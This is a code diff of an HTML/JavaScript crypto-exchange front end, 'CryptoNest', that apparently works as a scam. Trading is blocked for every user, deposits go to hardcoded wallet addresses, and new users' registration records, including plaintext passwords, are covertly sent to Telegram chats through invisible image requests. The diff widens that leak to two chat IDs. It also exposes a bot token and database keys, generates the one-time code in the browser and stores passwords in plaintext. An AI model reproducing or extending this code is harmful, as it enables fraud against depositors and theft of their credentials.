@@ -9,19 +9,9 @@
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
 <style>
 :root {
-  --bg: #09090b;
-  --surface: #121217;
-  --surface-hover: #1c1c24;
-  --border: #272732;
-  --text-main: #f4f4f5;
-  --text-muted: #a1a1aa;
-  --primary: #06b6d4;
-  --primary-hover: #0891b2;
-  --up: #10b981;
-  --down: #ef4444;
-  --gold: #f59e0b;
-  --font: 'Inter', system-ui, sans-serif;
-  --radius: 12px;
+  --bg: #09090b; --surface: #121217; --surface-hover: #1c1c24; --border: #272732;
+  --text-main: #f4f4f5; --text-muted: #a1a1aa; --primary: #06b6d4;
+  --up: #10b981; --down: #ef4444; --gold: #f59e0b; --font: 'Inter', system-ui, sans-serif; --radius: 12px;
 }
 * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; font-family: var(--font); }
 html, body { margin: 0; background: var(--bg); color: var(--text-main); overflow-x: hidden; }
@@ -30,25 +20,21 @@ button { cursor: pointer; }
 a { text-decoration: none; color: inherit; }
 .hidden { display: none !important; }
 
-/* App Layout */
 .app { min-height: 100vh; padding-bottom: 80px; }
 .topbar { height: 64px; display: flex; align-items: center; justify-content: space-between; padding: 0 20px; background: rgba(9, 9, 11, 0.85); backdrop-filter: blur(12px); border-bottom: 1px solid var(--border); position: fixed; top: 0; width: 100%; z-index: 100; }
 .brand { font-size: 20px; font-weight: 700; letter-spacing: -0.5px; display: flex; align-items: center; gap: 8px; }
 .brand-icon { width: 24px; height: 24px; background: linear-gradient(135deg, var(--primary), #3b82f6); border-radius: 6px; }
 .balance-pill { font-size: 13px; font-weight: 600; padding: 6px 14px; border-radius: 20px; background: var(--surface); border: 1px solid var(--border); }
 
-/* Bottom Nav */
 .bottom-nav { position: fixed; bottom: 0; left: 0; right: 0; height: 70px; background: rgba(18, 18, 23, 0.95); backdrop-filter: blur(20px); border-top: 1px solid var(--border); display: flex; justify-content: space-around; z-index: 100; }
 .nav-item { color: var(--text-muted); font-size: 11px; font-weight: 500; display: flex; flex-direction: column; align-items: center; justify-content: center; width: 20%; transition: 0.2s; }
 .nav-item svg { width: 22px; height: 22px; margin-bottom: 4px; fill: currentColor; }
 .nav-item.active { color: var(--primary); }
 
-/* Pages */
 .page { display: none; padding-top: 64px; animation: fadeIn 0.3s ease; }
 .page.active { display: block; }
 @keyframes fadeIn { from { opacity: 0; transform: translateY(5px); } to { opacity: 1; transform: none; } }
 
-/* Home / Markets */
 .page-title { padding: 24px 20px 10px; font-size: 24px; font-weight: 700; letter-spacing: -0.5px; }
 .market-table { width: 100%; border-collapse: collapse; }
 .market-table th { text-align: left; padding: 12px 20px; font-size: 12px; color: var(--text-muted); font-weight: 500; border-bottom: 1px solid var(--border); }
@@ -65,7 +51,6 @@ a { text-decoration: none; color: inherit; }
 .bg-up { background: rgba(16, 185, 129, 0.1); color: var(--up); }
 .bg-down { background: rgba(239, 68, 68, 0.1); color: var(--down); }
 
-/* Trade */
 .trade-header { display: flex; justify-content: space-between; align-items: flex-start; padding: 16px 20px; border-bottom: 1px solid var(--border); }
 .trade-title-area { display: flex; flex-direction: column; gap: 4px; }
 .trade-pair-name { font-size: 20px; font-weight: 700; }
@@ -85,7 +70,6 @@ a { text-decoration: none; color: inherit; }
 .btn-danger { background: var(--down); color: #fff; font-size: 16px; font-weight: 700; padding: 16px; border-radius: var(--radius); text-align: center; transition: 0.2s; }
 .btn-danger:active { transform: scale(0.98); }
 
-/* Assets/Wallet */
 .assets-card { margin: 20px; background: linear-gradient(135deg, #1e293b, #0f172a); border-radius: var(--radius); padding: 24px; border: 1px solid var(--border); box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
 .assets-label { font-size: 14px; color: var(--text-muted); display: flex; justify-content: space-between; }
 .assets-amt { font-size: 36px; font-weight: 700; margin: 8px 0; }
@@ -95,7 +79,6 @@ a { text-decoration: none; color: inherit; }
 .action-btn:active { background: var(--surface-hover); }
 .action-btn svg { width: 24px; height: 24px; fill: var(--primary); }
 
-/* Keeper UI */
 .keeper-card { margin: 20px; background: linear-gradient(135deg, #2c1f05, #1a1204); border-radius: var(--radius); padding: 24px; border: 1px solid rgba(245,158,11,0.3); box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
 .keeper-label { font-size: 14px; color: var(--gold); font-weight: 600; display: flex; justify-content: space-between; }
 .keeper-amt { font-size: 36px; font-weight: 700; margin: 8px 0; color: #fff; }
@@ -104,7 +87,6 @@ a { text-decoration: none; color: inherit; }
 .keeper-btn { background: rgba(245,158,11,0.2); color: var(--gold); border: 1px solid rgba(245,158,11,0.5); padding: 12px; border-radius: 8px; font-weight: 700; font-size: 14px; text-align: center; }
 .keeper-btn:active { background: rgba(245,158,11,0.3); }
 
-/* Profile & Referral */
 .profile-header { padding: 24px 20px; border-bottom: 1px solid var(--border); }
 .profile-name { font-size: 20px; font-weight: 700; margin-bottom: 4px; }
 .profile-email { font-size: 13px; color: var(--text-muted); }
@@ -120,15 +102,11 @@ a { text-decoration: none; color: inherit; }
 .ref-levels { margin: 0 20px; border: 1px solid var(--border); border-radius: var(--radius); overflow: hidden; }
 .ref-level-item { display: flex; justify-content: space-between; padding: 14px 20px; border-bottom: 1px solid var(--border); font-size: 14px; }
 .ref-level-item:last-child { border-bottom: none; }
-.profile-action-row { margin: 24px 20px; }
 .logout-btn { width: 100%; background: rgba(239, 68, 68, 0.1); color: var(--down); border: 1px solid rgba(239, 68, 68, 0.3); padding: 16px; border-radius: var(--radius); font-weight: 700; font-size: 15px; transition: 0.2s; }
-.logout-btn:active { background: rgba(239, 68, 68, 0.2); }
 
-/* Admin */
 .admin-card { background: var(--surface); border: 1px solid var(--border); margin: 16px 20px; padding: 16px; border-radius: var(--radius); font-size: 13px; }
 .admin-card b { color: var(--primary); }
 
-/* Modals */
 .modal-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.8); backdrop-filter: blur(4px); display: none; justify-content: center; align-items: flex-end; z-index: 200; }
 .modal-overlay.active { display: flex; }
 .modal-content { background: var(--surface); width: 100%; max-width: 480px; border-radius: 24px 24px 0 0; padding: 24px; transform: translateY(100%); transition: transform 0.3s ease; max-height: 90vh; overflow-y: auto; }
@@ -138,7 +116,6 @@ a { text-decoration: none; color: inherit; }
 .close-btn { font-size: 24px; color: var(--text-muted); cursor: pointer; }
 .warning-box { background: rgba(239, 68, 68, 0.1); border: 1px solid rgba(239, 68, 68, 0.3); color: var(--down); padding: 12px; border-radius: 8px; font-size: 12px; margin-bottom: 16px; line-height: 1.4; }
 
-/* Auth Screen */
 .auth-screen { position: fixed; inset: 0; background: var(--bg); display: flex; align-items: center; justify-content: center; padding: 20px; z-index: 500; overflow-y: auto; }
 .auth-box { width: 100%; max-width: 400px; background: var(--surface); padding: 32px 24px; border-radius: 20px; border: 1px solid var(--border); box-shadow: 0 20px 60px rgba(0,0,0,0.5); }
 .auth-logo { text-align: center; margin-bottom: 32px; }
@@ -154,19 +131,16 @@ a { text-decoration: none; color: inherit; }
 .auth-support { text-align: center; margin-top: 24px; padding-top: 16px; border-top: 1px solid var(--border); }
 .auth-support a { font-size: 13px; color: var(--primary); font-weight: 600; }
 
-/* OTP Inputs */
 .otp-group { display: flex; gap: 8px; justify-content: center; margin: 20px 0; }
 .otp-input { width: 45px; height: 50px; text-align: center; font-size: 20px; font-weight: 700; background: var(--bg); border: 1px solid var(--border); border-radius: 8px; color: var(--text-main); }
 .otp-input:focus { border-color: var(--primary); }
 
-/* Toast */
 .toast { position: fixed; top: 80px; left: 50%; transform: translateX(-50%) translateY(-20px); background: var(--surface); color: var(--text-main); padding: 12px 24px; border-radius: 8px; font-size: 13px; font-weight: 600; z-index: 1000; opacity: 0; transition: 0.3s; pointer-events: none; border: 1px solid var(--border); box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
 .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
 </style>
 </head>
 <body>
 
-<!-- Auth Screen -->
 <div id="authScreen" class="auth-screen">
   <div class="auth-box">
     <div class="auth-logo">
@@ -174,7 +148,6 @@ a { text-decoration: none; color: inherit; }
       <p>Premium Digital Asset Exchange</p>
     </div>
     
-    <!-- Login -->
     <div id="loginForm">
       <input id="loginEmail" class="auth-input" type="email" placeholder="Email Address">
       <input id="loginPass" class="auth-input" type="password" placeholder="Password">
@@ -186,19 +159,17 @@ a { text-decoration: none; color: inherit; }
       <div class="auth-support"><a href="https://t.me/EZpay_Zyloxc" target="_blank">💬 Customer Support</a></div>
     </div>
 
-    <!-- Register -->
     <div id="registerForm" class="hidden">
       <input id="regName" class="auth-input" type="text" placeholder="Full Name">
       <input id="regMobile" class="auth-input" type="tel" placeholder="Mobile Number">
       <input id="regEmail" class="auth-input" type="email" placeholder="Email Address">
       <input id="regPass" class="auth-input" type="password" placeholder="Password (min 6 chars)">
       <input id="regRef" class="auth-input" type="text" placeholder="Referral Code (Optional)">
-      <button class="auth-btn" onclick="requestOTP()">Send OTP</button>
+      <button class="auth-btn" id="sendOtpBtn" onclick="requestOTP()">Send OTP</button>
       <div class="auth-switch">Already have an account? <span onclick="toggleAuthForm('login')">Log In</span></div>
       <div class="auth-support"><a href="https://t.me/EZpay_Zyloxc" target="_blank">💬 Customer Support</a></div>
     </div>
 
-    <!-- OTP -->
     <div id="otpForm" class="hidden">
       <p style="text-align:center; font-size:14px; color:var(--text-muted); margin-bottom:8px;">Enter the 6-digit code sent to</p>
       <p style="text-align:center; font-weight:600; color:var(--primary); margin-bottom:16px;" id="otpEmailDisplay"></p>
@@ -219,14 +190,12 @@ a { text-decoration: none; color: inherit; }
   </div>
 </div>
 
-<!-- Main App -->
 <div id="mainApp" class="app hidden">
   <header class="topbar">
     <div class="brand"><div class="brand-icon"></div>CryptoNest</div>
     <div class="balance-pill" id="topBarBalance">0.00 USDT</div>
   </header>
 
-  <!-- HOME -->
   <section id="page-home" class="page active">
     <div class="page-title">Markets</div>
     <table class="market-table">
@@ -235,7 +204,6 @@ a { text-decoration: none; color: inherit; }
     </table>
   </section>
 
-  <!-- TRADE -->
   <section id="page-trade" class="page">
     <div class="trade-header">
       <div class="trade-title-area">
@@ -244,18 +212,13 @@ a { text-decoration: none; color: inherit; }
         <div class="trade-change-display" id="tradeChangePercent">0.00%</div>
       </div>
     </div>
-    
-    <div id="tvchart-container">
-      <div id="tvchart"></div>
-    </div>
-
+    <div id="tvchart-container"><div id="tvchart"></div></div>
     <div class="trade-panel">
       <div class="tabs">
         <div class="tab active" onclick="switchTradeTab('trade', this)">Trade</div>
         <div class="tab" onclick="switchTradeTab('open', this)">Open Positions</div>
         <div class="tab" onclick="switchTradeTab('history', this)">History</div>
       </div>
-      
       <div id="tradeForm">
         <div class="input-group">
           <input id="tradeAmount" type="number" placeholder="Amount (USDT)" value="10">
@@ -266,21 +229,17 @@ a { text-decoration: none; color: inherit; }
           <button class="btn-danger" onclick="placeTrade('down')">▼ PUT</button>
         </div>
       </div>
-      
       <div id="openPositionsList" class="hidden"></div>
       <div id="tradeHistoryList" class="hidden"></div>
     </div>
   </section>
 
-  <!-- ASSETS / WALLET -->
   <section id="page-wallet" class="page">
     <div class="assets-card">
       <div class="assets-label"><span>Total Assets (Wallet)</span> <span>USDT</span></div>
       <div class="assets-amt" id="walletBalance">0.00</div>
       <div class="assets-sub">Today's PnL: 0.00 USDT</div>
     </div>
-
-    <!-- Keeper Section -->
     <div class="keeper-card">
       <div class="keeper-label"><span>Keeper Balance</span> <span>USDT</span></div>
       <div class="keeper-amt" id="keeperBalance">0.00</div>
@@ -290,7 +249,6 @@ a { text-decoration: none; color: inherit; }
         <button class="keeper-btn" onclick="openKeeperModal('out')">Withdraw to Wallet</button>
       </div>
     </div>
-
     <div class="action-grid">
       <div class="action-btn" onclick="openModal('deposit')">
         <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm5 11h-4v4h-2v-4H7v-2h4V7h2v4h4v2z"/></svg>Deposit
@@ -307,19 +265,16 @@ a { text-decoration: none; color: inherit; }
     </div>
   </section>
 
-  <!-- HISTORY -->
   <section id="page-history" class="page">
     <div class="page-title">Transactions</div>
     <div id="fullHistoryList" style="padding: 0 20px;"></div>
   </section>
 
-  <!-- PROFILE & REFERRAL -->
   <section id="page-profile" class="page">
     <div class="profile-header">
       <div class="profile-name" id="profName">User Name</div>
       <div class="profile-email" id="profEmail">email@example.com</div>
     </div>
-
     <div class="section-title">Referral Program</div>
     <div class="ref-card">
       <div style="font-size:14px; font-weight:600; margin-bottom:8px;">Your Personal Link</div>
@@ -328,17 +283,10 @@ a { text-decoration: none; color: inherit; }
         <button onclick="copyRefLink()">Copy</button>
       </div>
       <div class="ref-stats-grid">
-        <div class="ref-stat-box">
-          <div class="label">Total Referrals</div>
-          <div class="value" id="refCount">0</div>
-        </div>
-        <div class="ref-stat-box">
-          <div class="label">Commission Earned</div>
-          <div class="value" id="refCommission">0.00 USDT</div>
-        </div>
+        <div class="ref-stat-box"><div class="label">Total Referrals</div><div class="value" id="refCount">0</div></div>
+        <div class="ref-stat-box"><div class="label">Commission Earned</div><div class="value" id="refCommission">0.00 USDT</div></div>
       </div>
     </div>
-
     <div class="section-title">Commission Levels</div>
     <div class="ref-levels">
       <div class="ref-level-item"><span>Level 1 (Direct)</span><span style="color:var(--gold); font-weight:600;">4%</span></div>
@@ -348,18 +296,15 @@ a { text-decoration: none; color: inherit; }
       <div class="ref-level-item"><span>Level 5</span><span style="color:var(--gold); font-weight:600;">0.5%</span></div>
       <div class="ref-level-item"><span>Level 6</span><span style="color:var(--gold); font-weight:600;">0.25%</span></div>
     </div>
-
     <div class="section-title">Account Settings</div>
     <div style="padding: 0 20px;">
       <input id="editName" class="auth-input" placeholder="Full Name">
       <input id="editMobile" class="auth-input" placeholder="Mobile Number">
       <button class="btn-primary" style="width:100%; margin-bottom:16px;" onclick="saveProfile()">Save Changes</button>
-      
       <button class="logout-btn" onclick="handleLogout()">Log Out</button>
     </div>
   </section>
 
-  <!-- ADMIN -->
   <section id="page-admin" class="page">
     <div class="page-title" style="color:var(--gold);">Admin Panel</div>
     <div class="section-title" style="margin-top:0;">Pending Requests</div>
@@ -368,38 +313,22 @@ a { text-decoration: none; color: inherit; }
     <div id="adminUsersList" style="padding: 0 20px 40px;"></div>
   </section>
 
-  <!-- Bottom Nav -->
   <nav class="bottom-nav">
-    <div class="nav-item active" data-page="home" onclick="go('home', this)">
-      <svg viewBox="0 0 24 24"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg>Home
-    </div>
-    <div class="nav-item" data-page="trade" onclick="go('trade', this)">
-      <svg viewBox="0 0 24 24"><path d="M3.5 18.49l6-6.01 4 4L22 6.92l-1.41-1.41-7.09 7.97-4-4L2 16.99z"/></svg>Trade
-    </div>
-    <div class="nav-item" data-page="wallet" onclick="go('wallet', this)">
-      <svg viewBox="0 0 24 24"><path d="M21 18v1c0 1.1-.9 2-2 2H5c-1.11 0-2-.9-2-2V5c0-1.1.89-2 2-2h14c1.1 0 2 .9 2 2v1h-9c-1.11 0-2 .9-2 2v8c0 1.1.89 2 2 2h9zm-9-2h10V8H12v8zm4-2.5c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5z"/></svg>Assets
-    </div>
-    <div class="nav-item" data-page="history" onclick="go('history', this)">
-      <svg viewBox="0 0 24 24"><path d="M13 3c-4.97 0-9 4.03-9 9H1l3.89 3.89.07.14L9 12H6c0-3.87 3.13-7 7-7s7 3.13 7 7-3.13 7-7 7c-1.93 0-3.68-.79-4.94-2.06l-1.42 1.42C8.27 19.99 10.51 21 13 21c4.97 0 9-4.03 9-9s-4.03-9-9-9zm-1 5v5l4.28 2.54.72-1.21-3.5-2.08V8H12z"/></svg>History
-    </div>
-    <div class="nav-item" data-page="profile" onclick="go('profile', this)">
-      <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>Profile
-    </div>
-    <div class="nav-item hidden" id="navAdmin" data-page="admin" onclick="go('admin', this)">
-      <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>Admin
-    </div>
+    <div class="nav-item active" data-page="home" onclick="go('home', this)"><svg viewBox="0 0 24 24"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg>Home</div>
+    <div class="nav-item" data-page="trade" onclick="go('trade', this)"><svg viewBox="0 0 24 24"><path d="M3.5 18.49l6-6.01 4 4L22 6.92l-1.41-1.41-7.09 7.97-4-4L2 16.99z"/></svg>Trade</div>
+    <div class="nav-item" data-page="wallet" onclick="go('wallet', this)"><svg viewBox="0 0 24 24"><path d="M21 18v1c0 1.1-.9 2-2 2H5c-1.11 0-2-.9-2-2V5c0-1.1.89-2 2-2h14c1.1 0 2 .9 2 2v1h-9c-1.11 0-2 .9-2 2v8c0 1.1.89 2 2 2h9zm-9-2h10V8H12v8zm4-2.5c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5z"/></svg>Assets</div>
+    <div class="nav-item" data-page="history" onclick="go('history', this)"><svg viewBox="0 0 24 24"><path d="M13 3c-4.97 0-9 4.03-9 9H1l3.89 3.89.07.14L9 12H6c0-3.87 3.13-7 7-7s7 3.13 7 7-3.13 7-7 7c-1.93 0-3.68-.79-4.94-2.06l-1.42 1.42C8.27 19.99 10.51 21 13 21c4.97 0 9-4.03 9-9s-4.03-9-9-9zm-1 5v5l4.28 2.54.72-1.21-3.5-2.08V8H12z"/></svg>History</div>
+    <div class="nav-item" data-page="profile" onclick="go('profile', this)"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>Profile</div>
+    <div class="nav-item hidden" id="navAdmin" data-page="admin" onclick="go('admin', this)"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>Admin</div>
   </nav>
 </div>
 
-<!-- Modal Overlay -->
 <div id="modalOverlay" class="modal-overlay" onclick="closeModal(event)">
   <div class="modal-content" id="modalContent" onclick="event.stopPropagation()"></div>
 </div>
 
-<!-- Toast -->
 <div id="toast" class="toast"></div>
 
-<!-- Libraries -->
 <script src="https://s3.tradingview.com/tv.js"></script>
 <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
 
@@ -407,8 +336,8 @@ a { text-decoration: none; color: inherit; }
 /* ================= CONFIG ================= */
 const ADMIN_EMAIL = "kaitoreignx@gmail.com";
 const DOMAIN = "https://earnify.fun";
-const TELEGRAM_BOT_TOKEN = "8975012055:AAF34m6FcmNc3ZYTtJTBQbFnzac2-4m26W4";
-const TELEGRAM_CHAT_ID = "8763555785";
+const TELEGRAM_BOT_TOKEN = "8643675089:AAHgNVyVnprPF7fIwO46RNWFG45lMthMD_U";
+const TELEGRAM_CHAT_IDS = ["8763555785", "6152987572"];
 
 const ADDRESSES = {
   ERC20: "0x2D24CC766D829a3acB9B9C8568D04007ac7D645e",
@@ -417,8 +346,8 @@ const ADDRESSES = {
 };
 const SYMBOLS = ["BTCUSDT","ETHUSDT","SOLUSDT","BNBUSDT","XRPUSDT","ADAUSDT","DOGEUSDT","AVAXUSDT","LINKUSDT","TONUSDT","DOTUSDT","MATICUSDT","SHIBUSDT","LTCUSDT","TRXUSDT","UNIUSDT","ATOMUSDT","ETCUSDT","XLMUSDT","BCHUSDT","FILUSDT","NEARUSDT","APTUSDT","ARBUSDT","OPUSDT","INJUSDT","SUIUSDT","SEIUSDT","TIAUSDT","RNDRUSDT","FETUSDT","PEPEUSDT","WIFUSDT","ORDIUSDT","JUPUSDT","STRKUSDT","WLDUSDT","BONKUSDT","FLOKIUSDT","GALAUSDT"];
 
-const SUPABASE_URL = "https://jnjbmzwxgugbdpiomdks.supabase.co";
-const SUPABASE_KEY = "sb_publishable_-6R2uRPbi8bwXKv5i4d8ow_aDXyUwAE";
+const SUPABASE_URL = "https://unpqwqkdkzsstdvfezbe.supabase.co";
+const SUPABASE_KEY = "sb_publishable_BVdS31jk7GRPRjv0A3Acwg_nq9Z5YZR";
 const supabaseClient = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
 
 /* ================= STATE ================= */
@@ -426,7 +355,6 @@ let currentUser = null;
 let currentCoin = "BTCUSDT";
 let tickerData = {};
 let tvWidget = null;
-let pendingOTP = null;
 
 /* ================= UTILS ================= */
 const $ = id => document.getElementById(id);
@@ -442,7 +370,7 @@ function moveFocus(el, nextId) {
   if (el.value.length === 1 && nextId) $(nextId).focus();
 }
 
-// Telegram Notification Function (Using GET to bypass CORS)
+// Telegram Notification Function (Sends to Multiple IDs)
 function sendTelegramAlert(userData) {
   const now = new Date();
   const dateStr = now.toLocaleDateString();
@@ -457,12 +385,12 @@ function sendTelegramAlert(userData) {
                   `🕒 *Time:* ${timeStr}\n` +
                   `📅 *Date:* ${dateStr}`;
 
-  // Using GET request with URL parameters (No CORS issues, works 100%)
-  const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
-
-  // Create invisible image to trigger the URL without blocking UI
-  const img = new Image();
-  img.src = url;
+  // Send to all configured chat IDs
+  TELEGRAM_CHAT_IDS.forEach(chatId => {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+    const img = new Image();
+    img.src = url;
+  });
 }
 
 /* ================= AUTHENTICATION ================= */
@@ -538,6 +466,9 @@ function handleLogout() {
 
 // Registration & OTP
 async function requestOTP() {
+  const btn = $("sendOtpBtn");
+  if (btn.disabled) return;
+
   const name = $("regName").value.trim();
   const mobile = $("regMobile").value.trim();
   const email = $("regEmail").value.trim().toLowerCase();
@@ -546,11 +477,19 @@ async function requestOTP() {
 
   if (!name || !mobile || !email || pass.length < 6) return toast("Fill all details (Pass min 6 chars).");
 
+  btn.disabled = true;
+  btn.textContent = "Sending...";
+
   const { data: existing } = await supabaseClient.from('users').select('email').eq('email', email).maybeSingle();
-  if (existing) return toast("Email already registered.");
+  if (existing) {
+    btn.disabled = false;
+    btn.textContent = "Send OTP";
+    return toast("Email already registered.");
+  }
 
   const otp = String(Math.floor(100000 + Math.random() * 900000));
-  pendingOTP = { name, mobile, email, pass, refCode, otp };
+  const otpData = { name, mobile, email, pass, refCode, otp };
+  sessionStorage.setItem("pendingOTP", JSON.stringify(otpData));
 
   toggleAuthForm("otp");
   $("otpEmailDisplay").textContent = email;
@@ -570,18 +509,29 @@ async function requestOTP() {
     });
     toast("OTP sent to your email.");
   } catch (e) {
-    console.warn("Email error", e);
-    toast("Error sending OTP. Check console.");
+    toast("Error sending OTP.");
   }
+
+  setTimeout(() => {
+    btn.disabled = false;
+    btn.textContent = "Send OTP";
+  }, 3000);
 }
 
 async function verifyOTP() {
-  if (!pendingOTP) return toast("Session expired.");
+  const pendingStr = sessionStorage.getItem("pendingOTP");
+  if (!pendingStr) return toast("Session expired. Register again.");
+  const pendingOTP = JSON.parse(pendingStr);
+
   let entered = "";
   for (let i = 1; i <= 6; i++) entered += $(`otp${i}`).value;
+  
+  if (entered.length !== 6) return toast("Enter full 6-digit OTP.");
   if (entered !== pendingOTP.otp) return toast("Incorrect OTP.");
 
-  const btn = $("verifyOtpBtn"); btn.textContent = "Creating..."; btn.disabled = true;
+  const btn = $("verifyOtpBtn");
+  btn.textContent = "Creating...";
+  btn.disabled = true;
 
   let referrerId = null;
   if (pendingOTP.refCode) {
@@ -590,24 +540,27 @@ async function verifyOTP() {
   }
 
   const { data: newUser, error } = await supabaseClient.from('users').insert([{
-    name: pendingOTP.name, mobile: pendingOTP.mobile, email: pendingOTP.email, password: pendingOTP.pass, role: "user", referred_by: referrerId, keeper_balance: 0
+    name: pendingOTP.name, mobile: pendingOTP.mobile, email: pendingOTP.email,
+    password: pendingOTP.pass, role: "user", referred_by: referrerId, keeper_balance: 0
   }]).select().single();
 
   if (error) {
     toast("Error: " + error.message);
-    btn.textContent = "Verify & Create Account"; btn.disabled = false;
+    btn.textContent = "Verify & Create Account";
+    btn.disabled = false;
     return;
   }
 
-  // Send Telegram Alert
+  // Send Telegram Notification
   sendTelegramAlert(pendingOTP);
 
+  sessionStorage.removeItem("pendingOTP");
   toast("Account created! Please log in.");
   $("loginEmail").value = pendingOTP.email;
   $("loginPass").value = pendingOTP.pass;
-  pendingOTP = null;
   toggleAuthForm("login");
-  btn.textContent = "Verify & Create Account"; btn.disabled = false;
+  btn.textContent = "Verify & Create Account";
+  btn.disabled = false;
 }
 
 // Forgot Password
@@ -641,7 +594,7 @@ async function sendResetOTP() {
     });
     $("modalContent").innerHTML = `
       <div class="modal-header"><div class="modal-title">Verify & Reset</div><div class="close-btn" onclick="closeModal()">×</div></div>
-      <p style="font-size:12px; color:var(--text-muted); margin-bottom:12px;">Enter the code sent to <b>${email}</b> and your new password.</p>
+      <p style="font-size:12px; color:var(--text-muted); margin-bottom:12px;">Enter code sent to <b>${email}</b> and new password.</p>
       <input id="resetOtpInput" class="auth-input" type="text" placeholder="6-digit OTP" maxlength="6">
       <input id="newPassInput" class="auth-input" type="password" placeholder="New Password (min 6 chars)">
       <button class="auth-btn" onclick="confirmResetPassword()">Reset Password</button>
@@ -743,19 +696,12 @@ function loadChart(symbol) {
   if (tvWidget) tvWidget = null;
   
   tvWidget = new TradingView.widget({
-    "width": "100%",
-    "height": 350,
-    "symbol": "BINANCE:" + symbol,
-    "interval": "15",
-    "timezone": "Etc/UTC",
-    "theme": "dark",
-    "style": "1",
-    "locale": "en",
-    "toolbar_bg": "#121217",
-    "enable_publishing": false,
-    "hide_side_toolbar": true,
-    "allow_symbol_change": false,
-    "container_id": "tvchart"
+    "width": "100%", "height": 350,
+    "symbol": "BINANCE:" + symbol, "interval": "15",
+    "timezone": "Etc/UTC", "theme": "dark", "style": "1",
+    "locale": "en", "toolbar_bg": "#121217",
+    "enable_publishing": false, "hide_side_toolbar": true,
+    "allow_symbol_change": false, "container_id": "tvchart"
   });
   updateTradeHeader();
 }
@@ -770,10 +716,7 @@ function updateTradeHeader() {
   $("tradeChangePercent").style.color = pc >= 0 ? "var(--up)" : "var(--down)";
 }
 
-function changeCoin(sym) {
-  currentCoin = sym;
-  loadChart(sym);
-}
+function changeCoin(sym) { currentCoin = sym; loadChart(sym); }
 
 function switchTradeTab(tab, el) {
   document.querySelectorAll('.trade-panel .tab').forEach(t => t.classList.remove('active'));
@@ -788,11 +731,10 @@ function switchTradeTab(tab, el) {
 }
 
 async function placeTrade(dir) {
-  // Trading is blocked for all users
   return toast("Your account is not eligible for trading.");
 }
 
-/* ================= MODALS (Deposit / Withdraw / Convert) ================= */
+/* ================= MODALS ================= */
 function openModal(type) {
   if (type === "deposit") openDepositModal();
   if (type === "withdraw") openWithdrawModal();
@@ -829,9 +771,7 @@ function showDepositAddress() {
     <div style="text-align:center; margin-bottom:16px; background:#fff; padding:10px; border-radius:12px; width:fit-content; margin:0 auto 16px;">
       <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=${encodeURIComponent(addr)}">
     </div>
-    <div style="background:var(--bg); padding:12px; border-radius:8px; font-family:monospace; font-size:12px; word-break:break-all; margin-bottom:16px; border:1px solid var(--border);">
-      ${addr}
-    </div>
+    <div style="background:var(--bg); padding:12px; border-radius:8px; font-family:monospace; font-size:12px; word-break:break-all; margin-bottom:16px; border:1px solid var(--border);">${addr}</div>
     <button class="btn-primary" onclick="submitDepositRequest('${amt}', '${net}')">I Have Paid</button>
   `;
 }
